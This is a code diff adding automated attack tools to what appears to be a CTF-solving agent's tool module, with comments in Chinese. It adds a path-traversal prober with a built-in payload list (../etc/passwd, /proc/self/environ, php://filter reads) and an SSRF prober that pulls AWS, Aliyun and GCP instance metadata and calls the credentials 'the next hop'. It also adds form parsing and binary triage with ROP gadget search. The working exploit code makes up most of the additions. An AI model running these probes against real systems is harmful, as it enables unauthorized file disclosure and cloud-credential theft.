@@ -20,6 +20,7 @@
 """
 from __future__ import annotations
 
+import base64
 import hashlib
 import json
 import os
@@ -28,6 +29,9 @@ import shlex
 import shutil
 import subprocess
 import time
+import urllib.error
+import urllib.parse
+import urllib.request
 
 # 与 tools.py 同一套上限。刻意不从 tools 导入：toolext 被 tools 导入，
 # 反向 import 会成环（tools -> toolext -> tools）。这两个常量是纯数据，
@@ -974,6 +978,288 @@ class ToolExtras:
                 return right.strip()
         return ""
 
+    # ------------------------------------------------- 第八十一轮：四件新武器
+    # 用户审计八十一轮：c-02 路径穿越、a-15 上传绕过、d-06 SSRF 元数据、
+    # 二进制 6/13——共同点是「打法已知、手慢」：模型得徒手拼几十条请求。
+    # 这四件把整套打法压成一次调用，缺哪层就明说哪层。
+
+    def lfi_probe(self, url: str, param: str = "", timeout: int = 8,
+                  session: str = "") -> str:
+        """路径穿越 / 文件读取探针（c-02 `?path=` 的教训）。
+
+        一套 payload 全打：../ 穿越深度 1-6、编码变体（..%2f / %2e%2e/ /
+        ....// / 双编码）、php://filter base64 读、绝对路径（/etc/passwd、
+        /proc/self/environ、/flag…）。判据：root:*:0:0（passwd 形状）、
+        flag{...}、filter 输出 base64 解码后见 php/flag。param 不给就先扫
+        URL 现有 query 键；一个键都没有就按路径追加试。总墙钟封顶 ~60s+，
+        40 条请求不许吃满本题预算。
+        """
+        url = (url or "").strip()
+        if not url:
+            return "lfi_probe: missing url."
+        if "://" not in url:
+            url = "http://" + url
+        param = (param or "").strip()
+        per_to = max(1, min(int(timeout or 8), 8))
+        t_end = time.time() + max(60, per_to * 10)
+        st0, _h0, body0 = _http_get(url, per_to)
+        lines = [f"lfi_probe {url}"
+                 + (f" param={param}" if param else "")
+                 + f" — baseline status={st0} len={len(body0)}"]
+        keys: list = []
+        if param:
+            keys = [param]
+        else:
+            try:
+                qs = urllib.parse.urlsplit(url).query
+                keys = [k for k, _ in
+                        urllib.parse.parse_qsl(qs, keep_blank_values=True)][:6]
+            except ValueError:
+                keys = []
+        hits: list = []
+        n_req = 0
+        for payload in _lfi_payloads():
+            if time.time() > t_end or n_req >= 42:
+                break
+            tried = ([_url_set_query(url, k, payload) for k in keys]
+                     if keys else
+                     [url.rstrip("/") + "/" + payload.lstrip("/")])
+            for probe_url in tried:
+                if time.time() > t_end or n_req >= 42:
+                    break
+                n_req += 1
+                st, _hd, body = _http_get(probe_url, per_to)
+                ev = _lfi_evidence(body, payload)
+                if (not ev and st == 200 and body and body != body0
+                        and len(body) > max(400, len(body0) * 2)):
+                    ev = (f"body grew {len(body0)}->{len(body)} "
+                          f"(no passwd/flag shape — worth a look)")
+                if ev:
+                    hits.append(f"HIT [{payload[:60]}] -> {ev[:220]}")
+                    break
+            if len(hits) >= 6:
+                break                           # 证据够了，别把靶子打疼
+        lines.append(f"{n_req} request(s) fired.")
+        if hits:
+            lines += ["", "hits:"] + ["  " + h for h in hits]
+        else:
+            lines.append("no hit — the param may not read files; try "
+                         "web_forms (form surface), dir_scan (hidden paths), "
+                         "or cve_match (component known-file-read).")
+        return "\n".join(lines)
+
+    def web_forms(self, url: str, timeout: int = 10, session: str = "") -> str:
+        """表单解析（a-15 upload.php / 登录墙的教训）：猜字段之前先看页面。
+
+        <form>/input/select/textarea 全摊平——method/action/hidden CSRF/
+        勾选项，每张表再给一条现成的 http 提交模板。上传/登录/搜索类题
+        的第一站：字段名、隐藏域、按钮 name 一次看清。
+        """
+        url = (url or "").strip()
+        if not url:
+            return "web_forms: missing url."
+        if "://" not in url:
+            url = "http://" + url
+        st, _hd, body = _http_get(url, max(1, min(int(timeout or 10), 20)))
+        if st == 0:
+            return f"web_forms: {url} did not answer (status=0) — is the port alive?"
+        if st >= 400:
+            return (f"web_forms: {url} -> status {st}; the page itself may "
+                    f"need auth first (see cve_match / default creds).")
+        forms = _parse_forms(body, url)
+        if not forms:
+            return (f"web_forms: {url} (status {st}) has no <form> — try "
+                    f"dir_scan for hidden pages, or lfi_probe if a param "
+                    f"carries paths.")
+        out = [f"web_forms {url} — status {st}, {len(forms)} form(s):"]
+        for i, f in enumerate(forms[:8], 1):
+            out.append("")
+            out.append(f"form #{i}: method={f['method'].upper()} "
+                       f"action={f['action']}")
+            fields = f["fields"]
+            if fields:
+                out.append("  fields: " + ", ".join(
+                    (f"{n}[{t}]" + (f"={v[:24]}" if v else ""))
+                    for n, t, v in fields[:16]))
+            else:
+                out.append("  fields: (none)")
+            if f.get("csrf"):
+                out.append("  hidden/CSRF: "
+                           + ", ".join(f"{n}={v[:32]}" for n, v in f["csrf"][:6]))
+            if f["method"].upper() == "GET":
+                qs = "&".join(f"{urllib.parse.quote_plus(n)}="
+                              f"{urllib.parse.quote_plus(v or 'REPLACE')}"
+                              for n, _t, v in fields[:16] if n)
+                out.append(f"  fire: http method=GET url={f['action']}"
+                           + (f"?{qs}" if qs else ""))
+            else:
+                qs = "&".join(f"{urllib.parse.quote_plus(n)}="
+                              f"{urllib.parse.quote_plus(v or 'REPLACE')}"
+                              for n, _t, v in fields[:16] if n)
+                out.append(f"  fire: http method=POST url={f['action']} "
+                           f'body="{qs}"' if qs else
+                           f"  fire: http method=POST url={f['action']} "
+                           f'(multipart for file fields — shell with curl -F)')
+        if len(forms) > 8:
+            out.append(f"... {len(forms) - 8} more form(s) omitted.")
+        return "\n".join(out)
+
+    def bin_triage(self, target: str, timeout: int = 40, session: str = "") -> str:
+        """二进制分诊（二进制 6/13 的教训）：类型→保护→符号→字符串→ROP。
+
+        target 给本地路径或 http(s) URL（先下载进 workdir）。每步独立降级：
+        file/checksec/readelf/nm/strings/ROPgadget 缺哪个就说哪个 not
+        installed，剩下几样出几样——一次调用，缺多少层给多少层的结论。
+        """
+        target = (target or "").strip()
+        if not target:
+            return "bin_triage: missing target (path or URL)."
+        path = target
+        if target.lower().startswith(("http://", "https://")):
+            st, _hd, body = _http_get(target, max(5, min(int(timeout or 40), 30)))
+            if st == 0 or not body:
+                return (f"bin_triage: download {target} failed "
+                        f"(status={st}, {len(body)} bytes).")
+            name = os.path.basename(urllib.parse.urlsplit(target).path) or "download.bin"
+            path = os.path.join(self.workdir,
+                                "bintriage_" + _key(target)[:8] + "_" + name)
+            try:
+                with open(path, "w", encoding="utf-8", errors="replace") as fh:
+                    fh.write(body)
+            except OSError as e:
+                return f"bin_triage: cannot save to workdir: {e}"
+        elif not os.path.isfile(path):
+            return f"bin_triage: {target} is not a file here (and not a URL)."
+        try:
+            size = os.path.getsize(path)
+        except OSError:
+            size = 0
+        lines = [f"bin_triage {path} ({size} bytes) — magic: {_sniff_magic(path)}"]
+        to = max(1, int(timeout or 40))
+        if self._which("file"):
+            res = _ext_out(self._ext_run(["file", "-b", path],
+                                         timeout=to, session=session, gate=False))
+            lines.append("file: " + (res.strip().splitlines()[0][:160]
+                                     if res.strip() else "(empty)"))
+        else:
+            lines.append("file: not installed here (magic sniff above stands)")
+        if self._which("checksec"):
+            res = _ext_out(self._ext_run(["checksec", "--file=" + path],
+                                         timeout=to, session=session, gate=False))
+            keep = [l.strip() for l in res.splitlines()
+                    if any(k in l for k in ("RELRO", "Stack", "NX", "PIE",
+                                            "RUNPATH", "Fortify", "Canary"))]
+            lines.append("checksec: " + ("; ".join(keep[:6])
+                                         if keep else (res.strip()[:160] or "(empty)")))
+        else:
+            lines.append("checksec: not installed here — shell fallback: "
+                         "python3 -c \"from pwn import *; "
+                         f"print(checksec('{path}'))\"")
+        if self._which("readelf"):
+            res = _ext_out(self._ext_run(["readelf", "-h", path],
+                                         timeout=to, session=session, gate=False))
+            keep = [l.strip() for l in res.splitlines()
+                    if l.strip().startswith(("Type:", "Machine:", "Entry point"))]
+            if keep:
+                lines.append("elf: " + " | ".join(keep[:4]))
+        if self._which("nm"):
+            res = _ext_out(self._ext_run(["nm", path],
+                                         timeout=to, session=session, gate=False))
+            syms = [l for l in res.splitlines() if re.search(r"\s[TtWwiI]\s", l)]
+            interesting = [l.strip() for l in syms
+                           if re.search(r"(?i)\b(main|win|flag|vuln|system|"
+                                        r"exec|secret|backdoor|menu)\b", l)]
+            lines.append(f"nm: {len(syms)} symbols"
+                         + ("; interesting: "
+                            + ", ".join(x.split()[-1] for x in interesting[:12])
+                            if interesting else ""))
+        if self._which("strings"):
+            res = _ext_out(self._ext_run(["strings", "-n", "6", path],
+                                         timeout=to, session=session, gate=False))
+            allstr = [l.strip() for l in res.splitlines() if l.strip()]
+            flaghits = [s for s in allstr if _FLAG_RE.search(s)][:5]
+            kw = [s for s in allstr
+                  if re.search(r"(?i)(pass|word|key|secret|token|flag|http|"
+                               r"\.php|login|admin|bin/)", s)][:15]
+            lines.append(f"strings: {len(allstr)} runs (>=6 chars)")
+            if flaghits:
+                lines.append("  flag-shaped: " + " | ".join(x[:80] for x in flaghits))
+            if kw:
+                lines.append("  keywords: " + " | ".join(x[:60] for x in kw))
+        if self._which("ROPgadget"):
+            res = _ext_out(self._ext_run(["ROPgadget", "--binary", path],
+                                         timeout=to, session=session, gate=False))
+            gadgets = [l for l in res.splitlines()
+                       if " : " in l and not l.startswith("[")]
+            lines.append(f"ROPgadget: {len(gadgets)} gadgets")
+            poppers = [g.strip() for g in gadgets
+                       if re.search(r"pop (rdi|rsi|rdx|rax)", g)][:8]
+            if poppers:
+                lines.append("  poppers: " + " | ".join(x[:70] for x in poppers))
+        else:
+            lines.append("ROPgadget: not installed here — skip ROP or "
+                         "shell-pip it; strings/symbols above still stand.")
+        return "\n".join(lines)
+
+    def ssrf_meta(self, url: str, param: str = "", timeout: int = 8,
+                  session: str = "") -> str:
+        """SSRF → 云元数据（d-06 的教训）：双向探。
+
+        ① 直连各元数据源（agent 自己的容器可能恰好在云上）；
+        ② 把目标 URL 的每个 query 键换成元数据 URL 再发——哪个键回的是
+        元数据内容，哪个就是 SSRF 注入点。命中后凭据/角色名常是下一跳。
+        """
+        url = (url or "").strip()
+        if not url:
+            return "ssrf_meta: missing url."
+        if "://" not in url:
+            url = "http://" + url
+        per_to = max(1, min(int(timeout or 8), 10))
+        _st, _hd, base_body = _http_get(url, per_to)
+        out = [f"ssrf_meta {url} — baseline status={_st} len={len(base_body)}"]
+        hits = 0
+        for name, src, hdrs in _META_SOURCES:
+            st, _h, body = _http_get(src, per_to, headers=hdrs)
+            if st == 200 and body.strip():
+                hits += 1
+                fm = _FLAG_RE.search(body)
+                out.append(f"DIRECT {name}: status=200 len={len(body)}"
+                           + (f" FLAG {fm.group(0)}" if fm else "")
+                           + " body: " + body.strip()[:120].replace("\n", " "))
+        keys: list = []
+        if param:
+            keys = [param]
+        else:
+            try:
+                qs = urllib.parse.urlsplit(url).query
+                keys = [k for k, _ in
+                        urllib.parse.parse_qsl(qs, keep_blank_values=True)][:6]
+            except ValueError:
+                keys = []
+        if not keys:
+            out.append("no query params on the target URL to swap — "
+                       "pass param= explicitly.")
+        for k in keys:
+            for name, src, hdrs in _META_SOURCES:
+                probe = _url_set_query(url, k, src)
+                st, _h, body = _http_get(probe, per_to, headers=hdrs)
+                if st == 200 and body.strip() and body != base_body:
+                    hits += 1
+                    fm = _FLAG_RE.search(body)
+                    out.append(f"VIA ?{k}= -> {name}: status=200 "
+                               f"len={len(body)}"
+                               + (f" FLAG {fm.group(0)}" if fm else "")
+                               + " body: " + body.strip()[:160].replace("\n", " "))
+                    break                       # 一个键中一次就够，别刷屏
+        if not hits:
+            out.append("no metadata hit — endpoint may not fetch URLs; try "
+                       "POST body / headers / other params, or the flag is "
+                       "elsewhere entirely.")
+        else:
+            out.append(f"{hits} hit(s) — metadata creds/role names often "
+                       f"unlock the next hop; report_flag anything flag-shaped.")
+        return "\n".join(out)
+
     # ------------------------------------------------------------- 状态盒
     def _ext_state(self) -> dict:
         """扩展层的可变状态（监听 socket、持久 bash）。
@@ -1451,3 +1737,249 @@ def _parse_nmap_grepable(text: str) -> list:
             out.append((port, state, svc or proto, ver))
     out.sort(key=lambda r: r[0])
     return out
+
+
+# ------------------------------------------------------- 第八十一轮：小工具
+# 与 agent.FLAG_RE 同语义（toolext 不 import agent——保持单向依赖）。
+_FLAG_RE = re.compile(r"\b\w{1,20}\{[^{}\n]{1,300}\}")
+
+# ssrf_meta 的元数据源（按命中概率排；GCP 要那个头才给货）。
+_META_SOURCES = (
+    ("aws-169", "http://169.254.169.254/latest/meta-data/", None),
+    ("aws-userdata", "http://169.254.169.254/latest/user-data/", None),
+    ("aliyun", "http://100.100.100.200/latest/meta-data/", None),
+    ("gcp", "http://metadata.google.internal/computeMetadata/v1/",
+     {"Metadata-Flavor": "Google"}),
+)
+
+
+def _decode_body(raw: bytes, ctype: str) -> str:
+    cs = "utf-8"
+    m = re.search(r"charset=([\w-]+)", ctype or "", re.I)
+    if m:
+        cs = m.group(1)
+    try:
+        return raw.decode(cs, "replace")
+    except (LookupError, TypeError, ValueError):
+        return raw.decode("utf-8", "replace")
+
+
+def _http_get(url: str, timeout: int = 8,
+              headers: dict | None = None) -> tuple:
+    """永不抛的单发 GET -> (status, headers, body)。status 0 = 连接级失败。
+
+    不复用 self.http：那位的输出是给模型读的排版块（headers/body 分节、
+    截断），这里要的是可解析的原始三件套。40x/50x 也当答案收（HTTPError）。
+    """
+    req = urllib.request.Request(url, headers=dict(headers or {}), method="GET")
+    req.add_header("User-Agent", "Mozilla/5.0 (qzz-agent)")
+    try:
+        with urllib.request.urlopen(req, timeout=max(1, int(timeout))) as r:
+            raw = r.read(400_000)
+            hdrs = ({k.lower(): v for k, v in r.headers.items()}
+                    if r.headers else {})
+            return (int(getattr(r, "status", 0) or 0), hdrs,
+                    _decode_body(raw, hdrs.get("content-type", "")))
+    except urllib.error.HTTPError as e:
+        try:
+            raw = e.read(400_000)
+        except Exception:                                   # noqa: BLE001
+            raw = b""
+        hdrs = ({k.lower(): v for k, v in e.headers.items()}
+                if e.headers else {})
+        return (int(e.code or 0), hdrs,
+                _decode_body(raw, hdrs.get("content-type", "")))
+    except Exception:                                       # noqa: BLE001
+        return 0, {}, ""                                    # URLError/超时/垃圾 URL
+
+
+def _url_set_query(url: str, key: str, value: str) -> str:
+    """把 URL 某个 query 键的值换成 value（键不存在则追加）。"""
+    sp = urllib.parse.urlsplit(url)
+    try:
+        pairs = urllib.parse.parse_qsl(sp.query, keep_blank_values=True)
+    except ValueError:
+        pairs = []
+    out = [(k, value) if k == key else (k, v) for k, v in pairs]
+    if not any(k == key for k, _ in pairs):
+        out.append((key, value))
+    q = urllib.parse.urlencode(out)
+    return urllib.parse.urlunsplit((sp.scheme, sp.netloc, sp.path, q,
+                                    sp.fragment))
+
+
+def _lfi_payloads() -> list:
+    """lfi_probe 的固定 payload 集（~38 条）：穿越深度 → 编码变体 →
+    php://filter → 绝对路径。顺序即优先级，前 42 条请求内见分晓。"""
+    out: list = []
+    for n in range(1, 7):
+        out.append("../" * n + "etc/passwd")
+    for n in range(1, 4):
+        out.append(".." + "%2f" * n + "etc/passwd")
+    for n in range(1, 4):
+        out.append("%2e%2e/" * n + "etc/passwd")
+    for n in range(1, 3):
+        out.append("....//" * n + "etc/passwd")
+    for n in range(1, 3):
+        out.append("%252e%252e%252f" * n + "etc/passwd")
+    out += ["/etc/passwd", "/etc/hosts", "/proc/self/environ",
+            "/proc/self/cmdline", "/flag", "/flag.txt",
+            "/var/www/html/index.php", "/usr/share/nginx/html/index.php",
+            "/app/app.py", "/config.php", "/index.php"]
+    for res in ("index.php", "config.php", "flag.php", "flag.txt", "app.py",
+                "settings.py", "db.php", "main.php", "../index.php",
+                "../config.php", "../flag.txt"):
+        out.append("php://filter/convert.base64-encode/resource=" + res)
+    return out
+
+
+def _lfi_evidence(body: str, payload: str) -> str:
+    """一次响应的证据判定：passwd 形状 / flag / filter base64 解码 / 空。"""
+    body = body or ""
+    m = _FLAG_RE.search(body)
+    if m:
+        return f"FLAG {m.group(0)}"
+    if "root:" in body and ":0:0" in body:
+        return "passwd shape (root:*:0:0…) — traversal works"
+    if "php://filter" in payload:
+        cand = re.sub(r"\s+", "", body)
+        best = ""
+        for mm in re.finditer(r"[A-Za-z0-9+/=]{24,}", cand):
+            if len(mm.group(0)) > len(best):
+                best = mm.group(0)
+        if best:
+            try:
+                dec = base64.b64decode(
+                    best + "=" * (-len(best) % 4)
+                ).decode("utf-8", "replace")
+            except (ValueError, TypeError):     # binascii.Error 是 ValueError  subclasses
+                dec = ""
+            if dec:
+                fm = _FLAG_RE.search(dec)
+                if ("<?php" in dec or fm or "root:" in dec
+                        or "<html" in dec.lower()):
+                    return ("filter decoded -> "
+                            + (fm.group(0) + " | " if fm else "")
+                            + dec[:160].replace("\n", " "))
+    return ""
+
+
+def _ext_out(res: str) -> str:
+    """_ext_run 输出形状 -> stdout 部分（超时/无 stdout 给空串）。"""
+    res = res or ""
+    if res.startswith("(timed out"):
+        return ""
+    if "--- stdout ---\n" in res:
+        return (res.split("--- stdout ---\n", 1)[1]
+                .split("--- stderr ---", 1)[0])
+    return ""
+
+
+def _attr(attrs: str, name: str) -> str:
+    """HTML 标签属性串里抠一个属性值（三种引号形状都认）。"""
+    m = re.search(name + r"\s*=\s*(\"([^\"]*)\"|'([^']*)'|([^\s>]+))",
+                  attrs or "", re.I)
+    if not m:
+        return ""
+    return m.group(2) if m.group(2) is not None else (m.group(3) or m.group(4) or "")
+
+
+_FORM_RE = re.compile(r"<form\b([^>]*)>(.*?)</form\b[^>]*>", re.I | re.S)
+_FIELD_TAG_RE = re.compile(r"<(input|select|textarea|button)\b([^>]*)>", re.I)
+
+
+def _parse_forms(html: str, base_url: str) -> list:
+    """页面 -> [{method, action, fields[(name,type,value)], csrf[(n,v)]}]。
+
+    正则而不是 HTMLParser：表单页就几十行标记，HTMLParser 的状态机回调
+    在这儿是杀鸡用牛刀，且永不抛的语义自己兜得住（解析不出一张表 = 空列表）。
+    """
+    out: list = []
+    for fm in _FORM_RE.finditer(html or ""):
+        fattrs, inner = fm.group(1), fm.group(2)
+        method = (_attr(fattrs, "method") or "get").strip().lower()
+        action = _attr(fattrs, "action") or ""
+        try:
+            action = urllib.parse.urljoin(base_url, action) if action else base_url
+        except ValueError:
+            action = base_url
+        fields: list = []
+        csrf: list = []
+        for tm in _FIELD_TAG_RE.finditer(inner):
+            tag, tattrs = tm.group(1).lower(), tm.group(2)
+            if tag == "input":
+                itype = (_attr(tattrs, "type") or "text").strip().lower()
+                if itype in ("submit", "button", "image"):
+                    continue
+                name = _attr(tattrs, "name")
+                if not name:
+                    continue
+                val = _attr(tattrs, "value")
+                if itype in ("checkbox", "radio") \
+                        and not re.search(r"\bchecked\b", tattrs, re.I):
+                    continue
+                fields.append((name, itype, val))
+                if itype == "hidden":
+                    csrf.append((name, val))
+            elif tag in ("select", "textarea"):
+                name = _attr(tattrs, "name")
+                if not name:
+                    continue
+                seg = inner[tm.end():]
+                cut = seg.lower().find("</" + tag)
+                seg = seg[:cut] if cut >= 0 else seg[:1500]
+                val = ""
+                if tag == "select":
+                    om = re.search(r"<option\b([^>]*)>([^<]*)", seg, re.I)
+                    if om:
+                        val = _attr(om.group(1), "value") or om.group(2).strip()[:64]
+                else:
+                    val = seg.strip()[:64]
+                fields.append((name, tag, val))
+        out.append({"method": method, "action": action,
+                    "fields": fields, "csrf": csrf})
+    return out
+
+
+def _sniff_magic(path: str) -> str:
+    """文件头魔术字节 -> 人话类型名（file 命令缺失时的兜底）。"""
+    try:
+        with open(path, "rb") as fh:
+            head = fh.read(16)
+    except OSError:
+        return "unreadable"
+    if not head:
+        return "empty file"
+    if head.startswith(b"\x7fELF"):
+        return "ELF"
+    if head.startswith(b"MZ"):
+        return "PE/MZ (exe/dll)"
+    if head.startswith(b"\xca\xfe\xba\xbe"):
+        return "cafebabe (Mach-O fat / Java class)"
+    if head.startswith(b"\xcf\xfa\xed\xfe") or head.startswith(b"\xce\xfa\xed\xfe"):
+        return "Mach-O"
+    if head.startswith(b"PK\x03\x04"):
+        return "zip container (jar/docx/xlsx?)"
+    if head.startswith(b"\x1f\x8b"):
+        return "gzip"
+    if head.startswith(b"BZh"):
+        return "bzip2"
+    if head.startswith(b"\xfd7zXZ"):
+        return "xz"
+    if head.startswith(b"7z\xbc\xaf"):
+        return "7z"
+    if head.startswith(b"\x89PNG"):
+        return "PNG"
+    if head.startswith(b"\xff\xd8\xff"):
+        return "JPEG"
+    if head.startswith(b"GIF8"):
+        return "GIF"
+    if head.startswith(b"%PDF"):
+        return "PDF"
+    if head.startswith(b"Rar!\x1a\x07"):
+        return "RAR"
+    if len(head) >= 6 and head[4:6] == b"\r\n":
+        return "Python bytecode (pyc)"
+    if all(32 <= b < 127 or b in (9, 10, 13) for b in head):
+        return "text/script (ascii)"
+    return "unknown binary"
